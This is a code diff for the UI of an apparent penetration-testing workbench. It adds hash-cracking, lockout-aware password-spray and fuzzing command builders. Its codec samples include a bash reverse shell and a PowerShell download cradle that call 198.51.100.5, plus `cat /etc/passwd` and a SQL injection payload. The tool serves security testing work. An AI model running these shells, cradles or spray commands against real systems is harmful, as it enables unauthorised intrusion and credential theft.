             + '<div class="wb-hash-head">' + badge + '<span class="wb-hash-name">' + esc(c.name) + '</span>' + mode + john + '</div>'
             + '<p class="wb-hash-note">' + esc(c.note) + '</p>'
@@ -612,17 +811,26 @@
             + pipe.map(function (step) {
                 return '<div class="wb-step-item"><div class="wb-xform-note">' + esc(step.label) + '</div>' + cmdRow(step.cmd, '', '', { locus: step.locus }) + '</div>';
               }).join('')
+            + kpExtra
             + '</div></div>';
         }).join('')
       + '</div>';
   }
 
   function hashidPanel() {
+    var p = engParams();
     return '<div class="wb-panel wb-panel-amber">'
       + '<div class="wb-panel-head"><div>'
       + '<h2 class="wb-panel-title">' + (OBOL.ic ? OBOL.ic('key') : '') + 'Hash Identifier, Auto-Cleaner &amp; *2john Extractors</h2>'
       + '<p class="wb-panel-sub">Paste any raw hash, secretsdump line, <code>/etc/shadow</code> entry, or multi-line Rubeus ticket. OBOL strips prefixes/line-wraps and builds the exact Hashcat &amp; John commands.</p>'
+      + wbCrossLinkBar([
+          { label: 'Crack Hashes Station (#/tools/crack)', href: '#/tools/crack' },
+          { label: 'Hashcat Builder (#/tools/tb-hashcat)', href: '#/tools/tb-hashcat' },
+          { label: 'KeePassXC CLI (#/tools/tb-keepassxc-cli)', href: '#/tools/tb-keepassxc-cli' }
+        ])
       + '</div></div>'
+      + '<div class="tb-warn wb-crack-discipline"><strong>3-Tier 5-Minute Cracking Discipline:</strong> Tier 1 Straight <code>rockyou.txt</code> (60s) -&gt; Tier 2 <code>rockyou.txt -r best64.rule</code> (3m) -&gt; Tier 3 Target-Derived Custom Wordlist (<code>cewl</code> / usernames) + rules. Cap offline runs at 5 minutes and pivot to enumeration if uncracked.</div>'
+      + (workspaceCapturedHashes().length ? ('<div class="wb-field-l" style="margin-top:8px">Captured Workspace Hashes</div><div class="wb-fill-chips">' + workspaceCapturedHashes().map(function (h) { return '<button type="button" class="wb-fill-chip" data-wb-sample="' + esc(h.val) + '">' + esc(h.kind) + '</button>'; }).join('') + '</div>') : '')
       + '<div class="wb-field-l" style="margin-top:0">Try a Sample Hash</div>'
       + '<div class="wb-fill-chips">'
       + HASH_SAMPLES.map(function (s) {
@@ -643,6 +851,7 @@
             + cmdRow(ex.extractCmd, '', '', { locus: 'kali$' })
             + '<div class="wb-xform-note" style="margin-top:6px">2. Crack extracted hash:</div>'
             + cmdRow('john --wordlist=/usr/share/wordlists/rockyou.txt ' + ex.extractCmd.split('>')[1].trim(), '', '', { locus: 'kali$' })
+            + (ex.id === 'keepass2john' && W.keepassInspectCmds ? ('<div class="wb-xform-note" style="margin-top:6px">3. Inspect unlocked vault (-k keyfile supported):</div>' + W.keepassInspectCmds(ex.file).map(function (st) { return cmdRow(st.cmd, '', '', { locus: st.locus }); }).join('')) : '')
             + '</div>';
         }).join('')
       + '</div></details>'
@@ -650,6 +859,7 @@
         { label: 'Hashcat Example Hashes', url: 'https://hashcat.net/wiki/doku.php?id=example_hashes' },
         { label: 'CrackStation Lookup', url: 'https://crackstation.net/' },
       ])
+      + wbIngestDrawer('hashid', p)
       + '</div>';
   }
 
@@ -730,7 +940,9 @@
       + attacks.map(function (a) {
           return '<div class="wb-step-item"><div class="wb-xform-note">' + esc(a.label) + '</div>' + cmdRow(a.cmd, '', '', { locus: a.locus }) + '</div>';
         }).join('')
-      + '</div></div></div></div>';
+      + '</div></div></div>'
+      + wbIngestDrawer('jwt', p)
+      + '</div>';
   }
 
   function jwtPanel() {
@@ -781,8 +993,49 @@
   }
 
   // ── 6. Lockout-Aware Spray Planner & Command Builder ────────────────────────────────────────
+  function activeAdPasswordPolicy(p) {
+    if (!p || !p.facts || typeof p.facts.values !== 'function') return null;
+    var pols = p.facts.values('ad.password_policy') || [];
+    if (!pols.length) return null;
+    var best = null;
+    pols.forEach(function (pol) {
+      if (!pol) return;
+      var rawT = pol.lockoutThreshold != null ? pol.lockoutThreshold : pol.threshold;
+      if (rawT == null) return;
+      var tNum = parseInt(rawT, 10);
+      if (isNaN(tNum) || tNum < 0) return;
+      var wRaw = pol.lockoutObservationWindow != null ? pol.lockoutObservationWindow : (pol.windowMin != null ? pol.windowMin : pol.lockoutDuration);
+      var wNum = (wRaw != null && !isNaN(parseInt(wRaw, 10)) && parseInt(wRaw, 10) > 0) ? parseInt(wRaw, 10) : 30;
+      var mNum = (pol.minPasswordLength != null && !isNaN(parseInt(pol.minPasswordLength, 10))) ? parseInt(pol.minPasswordLength, 10) : 0;
+      if (!best) {
+        best = { threshold: tNum, windowMin: wNum, minPasswordLength: mNum, fineGrained: Boolean(pol.fineGrained), psoName: pol.psoName || '' };
+        return;
+      }
+      // Prefer the strictest non-zero lockout threshold and longest observation window so PSOs never get tripped
+      if (tNum > 0 && (best.threshold === 0 || tNum < best.threshold)) best.threshold = tNum;
+      if (wNum > best.windowMin) best.windowMin = wNum;
+      if (mNum > best.minPasswordLength) best.minPasswordLength = mNum;
+      if (pol.fineGrained) { best.fineGrained = true; if (pol.psoName) best.psoName = pol.psoName; }
+    });
+    return best;
+  }
+
+  function syncSprayStateFromFacts(p) {
+    var pol = activeAdPasswordPolicy(p);
+    if (!pol) return null;
+    var key = String(pol.threshold) + ':' + String(pol.windowMin) + ':' + String(pol.minPasswordLength || 0) + ':' + String(pol.psoName || '');
+    if (!state.sprayUserEdited || state.sprayPolicyKey !== key) {
+      state.sprayThreshold = String(pol.threshold);
+      state.sprayWindow = String(pol.windowMin);
+      state.sprayPolicyKey = key;
+      state.sprayUserEdited = false;
+    }
+    return pol;
+  }
+
   function renderSprayOut() {
     var p = engParams();
+    syncSprayStateFromFacts(p);
     var plan = W.sprayPlan({
       threshold: state.sprayThreshold,
       windowMin: state.sprayWindow,
@@ -795,9 +1048,14 @@
         + '</div>';
     }
     var cmds = W.sprayCommands ? W.sprayCommands({
-      target: p.target,
+      target: p.targetIp,
+      dcIp: p.dcIp,
       domain: p.domain,
-      password: state.sprayCandidate,
+      adDomain: p.adDomain,
+      password: state.sprayCandidate || p.password,
+      nthash: state.sprayCandidate ? '' : p.nthash,
+      authType: state.sprayCandidate ? 'password' : p.authType,
+      realm: p.realm,
       userFile: state.sprayUserFile,
       safePerWindow: plan.noLockout ? 10 : plan.safePerWindow,
       windowMin: plan.windowMin || 30
@@ -818,30 +1076,39 @@
         + (plan.warnings.length ? plan.warnings.map(function (w) { return '<p class="wb-note wb-sp-warn">' + esc(w) + '</p>'; }).join('') : '')
         + '</div>';
     }
-    return '<div class="wb-sp-out">'
+    return wbStatusBanners(p, { showInBand: false })
+      + '<div class="wb-sp-out">'
       + tiles
-      + '<div class="wb-field-l" style="margin-top:16px">Ready-to-Run Spray Commands (Pre-Filled with Target &amp; Domain)</div>'
+      + '<div class="wb-field-l" style="margin-top:16px">Ready-to-Run Spray Commands (Pre-Filled with Target, DC &amp; Credential)</div>'
       + '<div class="wb-step-list">'
       + cmds.map(function (c) {
           return '<div class="wb-step-card wb-card-amber"><div class="wb-xform-l">' + esc(c.label) + '</div>' + cmdRow(c.cmd, '', '', { locus: c.locus }) + '</div>';
         }).join('')
-      + '</div></div>';
+      + '</div></div>'
+      + wbIngestDrawer('spray', p);
   }
 
   function sprayPanel() {
     var p = engParams();
-    var syncedPolicy = false;
-    if (p.facts && p.facts.values) {
-      var pol = p.facts.values('ad.password_policy')[0];
-      if (pol && pol.threshold != null) {
-        syncedPolicy = true;
-      }
+    var pol = syncSprayStateFromFacts(p);
+    var syncedPolicy = Boolean(pol);
+    var policySummary = '';
+    if (pol) {
+      policySummary = (pol.fineGrained ? 'Fine-Grained PSO' + (pol.psoName ? ' (' + pol.psoName + ')' : '') : 'AD Password Policy')
+        + ' Synced: threshold ' + pol.threshold + ', reset window ' + pol.windowMin + 'm'
+        + (pol.minPasswordLength ? ', min length ' + pol.minPasswordLength : '');
     }
     return '<div class="wb-panel wb-panel-amber">'
       + '<div class="wb-panel-head"><div>'
       + '<h2 class="wb-panel-title">' + (OBOL.ic ? OBOL.ic('users') : '') + 'Lockout-Aware Password Spray Planner &amp; Command Builder</h2>'
-      + '<p class="wb-panel-sub">Enter the domain lockout threshold and observation window (from <code>nxc smb ' + esc(p.target) + ' --pass-pol</code> or <code>net accounts</code>) to compute your safe spray cadence and generate the exact commands.</p>'
-      + (syncedPolicy ? '<span class="wb-badge wb-badge-emerald">AD Password Policy Detected in Engagement</span>' : '')
+      + '<p class="wb-panel-sub">Enter the domain lockout threshold and observation window (from <code>nxc smb ' + esc(p.targetIp) + ' --pass-pol</code>, <code>nxc ldap ' + esc(p.dcIp) + ' --pso</code>, or <code>net accounts</code>) to compute your safe spray cadence and generate the exact commands.</p>'
+      + (syncedPolicy ? '<span class="wb-badge wb-badge-emerald">' + esc(policySummary) + '</span>' : '')
+      + wbCrossLinkBar([
+          { label: 'NetExec Station (#/tools/nxc-station)', href: '#/tools/nxc-station' },
+          { label: 'NetExec Builder (#/tools/tb-nxc)', href: '#/tools/tb-nxc' },
+          { label: 'Kerbrute Builder (#/tools/tb-kerbrute)', href: '#/tools/tb-kerbrute' },
+          { label: 'Crack Hashes Station (#/tools/crack)', href: '#/tools/crack' }
+        ])
       + '</div></div>'
       + '<div class="wb-params">'
       + '<label class="wb-param"><span>Lockout Threshold (0 = none)</span>'
@@ -851,7 +1118,7 @@
       + '<label class="wb-param"><span>Safety Margin</span>'
       + '<input id="wb-sp-margin" type="number" min="0" max="20" value="' + esc(state.sprayMargin) + '"></label>'
       + '<label class="wb-param"><span>Candidate Password to Spray</span>'
-      + '<input id="wb-sp-pass" type="text" value="' + esc(state.sprayCandidate) + '" placeholder="Autumn2026!"></label>'
+      + '<input id="wb-sp-pass" type="text" value="' + esc(state.sprayCandidate) + '" placeholder="' + esc(p.password) + '"></label>'
       + '<label class="wb-param"><span>User List File</span>'
       + '<input id="wb-sp-users" type="text" value="' + esc(state.sprayUserFile) + '" placeholder="users.txt"></label>'
       + '</div>'
@@ -864,15 +1131,15 @@
     if (mode === 'decode') {
       return [
         { label: 'Decode: Stacked Base64 + Hex', val: W.b64(W.hexEnc('flag{layered_secret_decoded}')) },
-        { label: 'Decode: PowerShell -enc', val: 'powershell -nop -w hidden -enc ' + W.psEnc('IEX(New-Object Net.WebClient).DownloadString("http://10.10.14.2:8000/shell.ps1")') },
-        { label: 'Decode: Wrapped Bash Base64', val: W.linuxB64Runner('bash -i >& /dev/tcp/10.10.14.2/4444 0>&1', 'bash') },
+        { label: 'Decode: PowerShell -enc', val: 'powershell -nop -w hidden -enc ' + W.psEnc('IEX(New-Object Net.WebClient).DownloadString("http://198.51.100.5:80/shell.ps1")') },
+        { label: 'Decode: Wrapped Bash Base64', val: W.linuxB64Runner('bash -i >& /dev/tcp/198.51.100.5/443 0>&1', 'bash') },
         { label: 'Decode: URL-Encoded SQLi', val: '%27%20UNION%20SELECT%201%2C%40%40version--%20-' },
       ];
     }
     return [
-      { label: 'Plaintext: Reverse Shell', val: 'bash -i >& /dev/tcp/10.10.14.2/4444 0>&1' },
+      { label: 'Plaintext: Reverse Shell', val: 'bash -i >& /dev/tcp/198.51.100.5/443 0>&1' },
       { label: 'Plaintext: Command Injection', val: 'cat /etc/passwd' },
-      { label: 'Plaintext: PowerShell Cradle', val: 'IEX(New-Object Net.WebClient).DownloadString("http://10.10.14.2:8000/shell.ps1")' },
+      { label: 'Plaintext: PowerShell Cradle', val: 'IEX(New-Object Net.WebClient).DownloadString("http://198.51.100.5:80/shell.ps1")' },
       { label: 'Decode: Stacked Base64 + Hex', val: W.b64(W.hexEnc('flag{layered_secret_decoded}')) },
     ];
   }
@@ -1165,6 +1432,7 @@
             + '</div>'
           : '')
       + '<div id="wb-sqli-out">' + renderSqliOut() + '</div>'
+      + wbIngestDrawer('sqli', engParams())
       + '</div>';
   }
 
@@ -1236,12 +1504,26 @@
     var p = engParams();
     var stack = detectedStackTags();
     var list = W.pickWordlists(state.wlTask, stack);
-    return '<div class="wb-wl-list">'
+    return wbStatusBanners(p, { showInBand: false })
+      + '<div class="wb-wl-list">'
       + list.map(function (w, i) {
           var badge = w.matched ? '<span class="wb-likely">Matches Detected Stack</span>' : (i === 0 ? '<span class="wb-likely">Start Here</span>' : '');
           var cmd = W.fuzzCmd
-            ? W.fuzzCmd({ task: w.task, tool: state.wlTool, path: w.path, target: p.target, domain: p.domain, user: p.user, ext: state.wlExt })
-            : W.wordlistCmd(w.task, w.path, p.target, state.wlExt);
+            ? W.fuzzCmd({
+                task: w.task,
+                tool: state.wlTool,
+                path: w.path,
+                target: p.target,
+                url: p.url,
+                dcIp: p.dcIp,
+                domain: p.domain,
+                adDomain: p.adDomain,
+                user: p.user,
+                password: p.password,
+                realm: p.realm,
+                ext: state.wlExt
+              })
+            : W.wordlistCmd(w.task, w.path, p.url || p.target, state.wlExt);
           return '<div class="wb-wl-card' + (i === 0 ? ' top' : '') + '">'
             + '<div class="wb-wl-head">' + badge + '<span class="wb-wl-name">' + esc(w.name) + '</span></div>'
             + '<p class="wb-hash-note">' + esc(w.note) + '</p>'
@@ -1249,7 +1531,8 @@
             + cmdRow(cmd, '', 'wb-cmd-listener', { locus: 'kali$' })
             + '</div>';
         }).join('')
-      + '</div>';
+      + '</div>'
+      + wbIngestDrawer('wordlists', p);
   }
 
   function wordlistsPanel() {
@@ -1270,6 +1553,11 @@
       + '<div class="wb-panel-head"><div>'
       + '<h2 class="wb-panel-title">' + (OBOL.ic ? OBOL.ic('list') : '') + 'Wordlist Picker &amp; Fuzzing Command Builder</h2>'
       + '<p class="wb-panel-sub">Select what you are fuzzing or enumerating, pick your tool, and copy a clean, comment-free command ready to paste directly into your terminal.</p>'
+      + wbCrossLinkBar([
+          { label: 'Web Content Discovery (#/tools/web-enum)', href: '#/tools/web-enum' },
+          { label: 'ffuf Builder (#/tools/tb-ffuf)', href: '#/tools/tb-ffuf' },
+          { label: 'Feroxbuster Builder (#/tools/tb-feroxbuster)', href: '#/tools/tb-feroxbuster' }
+        ])
       + '</div></div>'
       + '<div class="wb-field-l" style="margin-top:0">1. What Are You Enumerating / Fuzzing?</div>'
       + '<div class="wb-rs-opts">'
@@ -1299,7 +1587,7 @@
       + '<summary class="wb-extractor-sum">Custom Target Wordlist Generators (CeWL, Hashcat Rules, Username-Anarchy)</summary>'
       + '<div class="wb-step-list" style="margin-top:10px">'
       + (W.CUSTOM_WORDLIST_CMDS || []).map(function (c) {
-          var filled = String(c.cmd).replace(/\{\{target\}\}/g, p.target);
+          var filled = String(c.cmd).replace(/https?:\/\/\{\{target\}\}/gi, p.url).replace(/\{\{target\}\}/g, p.target);
           return '<div class="wb-step-card wb-card-violet"><div class="wb-xform-l">' + esc(c.label) + '</div>' + cmdRow(filled, '', '', { locus: c.locus }) + '</div>';
         }).join('')
       + '</div></details>'
@@ -1348,13 +1636,14 @@
         + Object.keys(lolHit.fns).map(function (fnKey) {
             return '<div class="wb-gtfo-fn"><div class="wb-field-l">' + esc(fnKey) + '</div>'
               + lolHit.fns[fnKey].map(function (item) {
-                  var filled = String(item.code || '').replace(/\{\{lhost\}\}/g, p.lhost).replace(/\{\{lport\}\}/g, p.lport).replace(/\{\{target\}\}/g, p.target);
+                  var filled = W.fill(String(item.code || ''), p);
                   return (item.description ? '<p class="wb-hash-note">' + esc(item.description) + '</p>' : '')
                     + cmdRow(filled, '', '', { locus: 'C:\\>' });
                 }).join('')
               + '</div>';
           }).join('')
-        + '</div>';
+        + '</div>'
+        + wbIngestDrawer('gtfobins', p);
     }
 
     // Check Linux GTFOBins exact match
@@ -1668,15 +1957,26 @@
     }
 
     var p = engParams();
+    var bindHtml = (OBOL.bind && typeof OBOL.bind.render === 'function')
+      ? '<div id="wb-bind-host" style="margin-top:12px">' + OBOL.bind.render({ compact: true }) + '</div>'
+      : '';
+    var quickToolsHtml = wbCrossLinkBar([
+      { label: 'NetExec / SMB (#/tools/tb-nxc)', href: '#/tools/tb-nxc' },
+      { label: 'AD & BloodHound (#/tools/tb-bloodhound-python)', href: '#/tools/tb-bloodhound-python' },
+      { label: 'Kerberos / Certipy (#/tools/tb-certipy)', href: '#/tools/tb-certipy' },
+      { label: 'RDP xfreerdp3 (#/tools/tb-xfreerdp3)', href: '#/tools/tb-xfreerdp3' }
+    ]);
     var heroHtml = '<header class="wb-hero">'
       + '<div class="wb-hero-top">'
       + '<div>'
       + '<div class="wb-kicker">' + (OBOL.ic ? OBOL.ic('terminal') : '') + ' OPERATOR WORKBENCH &middot; ' + TABS.length + ' OFFLINE BUILDERS &amp; DIAGNOSTIC TOOLS</div>'
       + '<h1 class="wb-h1">Workbench</h1>'
       + '<p class="wb-sub">Build reverse shells, stage files, configure pivots, forge JWTs, clean hashes, and diagnose errors. Every command auto-fills from your live engagement telemetry below.</p>'
+      + quickToolsHtml
       + '</div>'
       + (p.engName ? '<div class="wb-eng-badge"><span class="wb-eng-dot"></span>Linked to <strong>' + esc(p.engName) + '</strong></div>' : '')
       + '</div>'
+      + bindHtml
       + '<div class="wb-ctxbar" role="region" aria-label="Live Workbench Telemetry Parameters">'
       + '<label class="wb-ctx-pill wb-ctx-cyan"><span class="wb-ctx-k">TARGET IP</span><input type="text" data-wb-ctx="target" value="' + esc(p.target) + '" spellcheck="false"></label>'
       + '<label class="wb-ctx-pill wb-ctx-violet"><span class="wb-ctx-k">DOMAIN</span><input type="text" data-wb-ctx="domain" value="' + esc(p.domain) + '" spellcheck="false"></label>'
@@ -1736,8 +2036,33 @@
     }
   }
 
+  function syncCtxBarInputs(mount) {
+    var p = engParams();
+    var map = { target: p.target, domain: p.domain, lhost: p.lhost, lport: p.lport, user: p.user };
+    Object.keys(map).forEach(function (k) {
+      var el = mount.querySelector('[data-wb-ctx="' + k + '"]');
+      if (el) el.value = map[k];
+    });
+  }
+
   function mounted(ctx) {
     var mount = ctx.mount.querySelector('.wb') || ctx.mount;
+
+    var bindHost = mount.querySelector('#wb-bind-host');
+    if (bindHost && OBOL.bind && typeof OBOL.bind.mount === 'function') {
+      OBOL.bind.mount(bindHost, {
+        compact: true,
+        onChange: function () {
+          state.lhost = null;
+          state.lport = null;
+          state.target = null;
+          state.domain = null;
+          state.user = null;
+          syncCtxBarInputs(mount);
+          repaintActivePanel(mount);
+        }
+      });
+    }
 
     initActivePanelEffects(mount);
     if (OBOL.burpCopilot && typeof OBOL.burpCopilot.bindEvents === 'function') {
@@ -1846,12 +2171,25 @@
       Array.prototype.forEach.call(mount.querySelectorAll('[data-wb-tffile]'), function (b) { b.classList.toggle('on', b === t); });
       var out = mount.querySelector('#wb-tf-out'); if (out) out.innerHTML = renderTransferOut();
     });
+    U.on(mount, 'change', '#wb-tf-arsenal', function (e, t) {
+      if (!t.value) return;
+      state.tfFile = t.value;
+      var inp = mount.querySelector('#wb-tf-input'); if (inp) inp.value = state.tfFile;
+      Array.prototype.forEach.call(mount.querySelectorAll('[data-wb-tffile]'), function (b) {
+        b.classList.toggle('on', b.getAttribute('data-wb-tffile') === state.tfFile);
+      });
+      var out = mount.querySelector('#wb-tf-out'); if (out) out.innerHTML = renderTransferOut();
+    });
     U.on(mount, 'input', '#wb-tf-input', function (e, t) {
       state.tfFile = t.value;
       var out = mount.querySelector('#wb-tf-out'); if (out) out.innerHTML = renderTransferOut();
     });
+    U.on(mount, 'input', '#wb-tf-dir', function (e, t) {
+      state.tfServeDir = t.value.trim() || '~/.obol/arsenal/www';
+      var out = mount.querySelector('#wb-tf-out'); if (out) out.innerHTML = renderTransferOut();
+    });
     U.on(mount, 'input', '#wb-tf-port', function (e, t) {
-      state.tfPort = t.value.trim() || '8000';
+      state.tfPort = t.value.trim() || null;
       var out = mount.querySelector('#wb-tf-out'); if (out) out.innerHTML = renderTransferOut();
     });
 
@@ -1859,10 +2197,16 @@
     U.on(mount, 'click', '[data-wb-pivscen]', function (e, t) {
       state.pivScenario = t.getAttribute('data-wb-pivscen');
       var scen = (W.PIVOT_SCENARIOS || []).filter(function (s) { return s.id === state.pivScenario; })[0];
-      if (scen) state.pivValue = scen.defaultInput;
-      if (state.pivScenario === 'subnet-route' || state.pivScenario === 'subnet') state.pivTool = 'ligolo';
-      else if (state.pivScenario === 'reverse-relay') state.pivTool = 'native';
-      else state.pivTool = 'chisel';
+      if (state.pivScenario === 'subnet-route' || state.pivScenario === 'subnet' || state.pivScenario === 'double-pivot') {
+        state.pivValue = (state.pivScenario === 'double-pivot' && scen) ? scen.defaultInput : (engParams().subnet || (scen && scen.defaultInput) || '172.16.5.0/24');
+        state.pivTool = 'ligolo';
+      } else if (state.pivScenario === 'reverse-relay') {
+        if (scen) state.pivValue = scen.defaultInput;
+        state.pivTool = 'ligolo';
+      } else {
+        if (scen) state.pivValue = scen.defaultInput;
+        state.pivTool = 'ligolo';
+      }
       var host = mount.querySelector('#wb-active-host');
       if (host) host.innerHTML = pivotPanel();
     });
@@ -1908,7 +2252,7 @@
     });
     U.on(mount, 'click', '[data-wb-codecmode]', function (e, t) {
       var nextMode = t.getAttribute('data-wb-codecmode');
-      var defaultPlain = 'bash -i >& /dev/tcp/10.10.14.2/4444 0>&1';
+      var defaultPlain = 'bash -i >& /dev/tcp/198.51.100.5/443 0>&1';
       var defaultEncoded = W.b64(W.hexEnc('flag{layered_secret_decoded}'));
       if (nextMode === 'decode' && state.codecInput === defaultPlain && !state.codecStack.length) {
         state.codecInput = defaultEncoded;
@@ -2120,12 +2464,13 @@
     });
 
     // Spray Planner controls
-    U.on(mount, 'input', '#wb-sp-thresh, #wb-sp-win, #wb-sp-margin, #wb-sp-pass, #wb-sp-users', function () {
+    U.on(mount, 'input', '#wb-sp-thresh, #wb-sp-win, #wb-sp-margin, #wb-sp-pass, #wb-sp-users', function (e, t) {
       var th = mount.querySelector('#wb-sp-thresh');
       var wn = mount.querySelector('#wb-sp-win');
       var mg = mount.querySelector('#wb-sp-margin');
       var ps = mount.querySelector('#wb-sp-pass');
       var us = mount.querySelector('#wb-sp-users');
+      if (t && (t.id === 'wb-sp-thresh' || t.id === 'wb-sp-win')) state.sprayUserEdited = true;
       if (th) state.sprayThreshold = th.value;
       if (wn) state.sprayWindow = wn.value;
       if (mg) state.sprayMargin = mg.value;
@@ -2135,9 +2480,65 @@
       if (out) out.innerHTML = renderSprayOut();
     });
 
+    // Protected-port quick rotation
+    U.on(mount, 'click', '[data-wb-rotate-port]', function (e, t) {
+      var kind = t.getAttribute('data-wb-rotate-port') || 'lport';
+      var eng = (OBOL.store && OBOL.store.active) ? OBOL.store.active() : null;
+      var facts = (OBOL.store && OBOL.store.factSet) ? OBOL.store.factSet() : null;
+      if (kind === 'http') {
+        state.tfPort = null;
+        var resolvedHttp = (OBOL.ports && OBOL.ports.resolveStagingPort) ? OBOL.ports.resolveStagingPort(eng, facts, { servesArsenal: true }).port : '8000';
+        var hpInp = mount.querySelector('#wb-tf-port');
+        if (hpInp) hpInp.value = resolvedHttp;
+      } else {
+        state.lport = null;
+        if (eng && OBOL.store && OBOL.store.update) {
+          OBOL.store.update(function (ex) { if (ex.params) delete ex.params.lport; }, 'params');
+        }
+        syncCtxBarInputs(mount);
+      }
+      repaintActivePanel(mount);
+    });
+
+    // Closed-loop inline Paste Output -> Ingest to Target drawer
+    U.on(mount, 'click', '[data-wb-ingest-go]', function (e, t) {
+      var studioId = t.getAttribute('data-wb-ingest-go') || 'studio';
+      var drawer = t.closest ? t.closest('[data-wb-ingest-studio]') : null;
+      var ta = drawer ? drawer.querySelector('.wb-ingest-ta') : null;
+      var msgEl = drawer ? drawer.querySelector('.wb-ingest-msg') : null;
+      var raw = ta ? ta.value : '';
+      if (!raw || !raw.trim()) {
+        if (msgEl) msgEl.textContent = 'Paste command output above first.';
+        return;
+      }
+      if (!OBOL.ingest || typeof OBOL.ingest.run !== 'function') return;
+      var p = engParams();
+      var tgt = p.targetIp || p.target || '';
+      Promise.resolve(OBOL.ingest.ensureParsers ? OBOL.ingest.ensureParsers() : true).then(function () {
+        var res = OBOL.ingest.run({
+          text: raw,
+          command: state.lastCopiedCmd || ('wb-' + studioId),
+          scope: tgt ? ('host:' + tgt) : undefined,
+          source: 'workbench:' + studioId
+        });
+        var nAdded = (res && typeof res.added === 'number') ? res.added : ((res && res.added && res.added.length) || 0);
+        if (msgEl) {
+          msgEl.textContent = (res && res.ok !== false)
+            ? ('Ingested to ' + (tgt || 'engagement') + ' (' + nAdded + ' new fact' + (nAdded === 1 ? '' : 's') + ' minted).')
+            : 'Saved to engagement log.';
+        }
+        if (bindHost && OBOL.bind && typeof OBOL.bind.render === 'function') {
+          bindHost.innerHTML = OBOL.bind.render({ compact: true });
+        }
+        syncCtxBarInputs(mount);
+        repaintActivePanel(mount);
+      });
+    });
+
     // Copy buttons (also register in OBOL.ingest.setLastCopied for the Operator Attention Frame)
     U.on(mount, 'click', '.btn-copy', function (e, t) {
       var copiedCmd = t.getAttribute('data-copy') || '';
+      if (copiedCmd) state.lastCopiedCmd = copiedCmd;
       if (copiedCmd && OBOL.ingest && typeof OBOL.ingest.setLastCopied === 'function') {
         var sec = mount.classList && mount.classList.contains('wb') ? mount : mount.querySelector('.wb');
         var activeTab = (sec && sec.getAttribute('data-wb-active')) || 'revshell';
@@ -2145,7 +2546,7 @@
         OBOL.ingest.setLastCopied({
           command: copiedCmd,
           actionId: t.getAttribute('data-action') || ('wb-' + activeTab),
-          target: p.target || '',
+          target: p.targetIp || p.target || '',
           source: 'workbench:' + activeTab
         });
       }
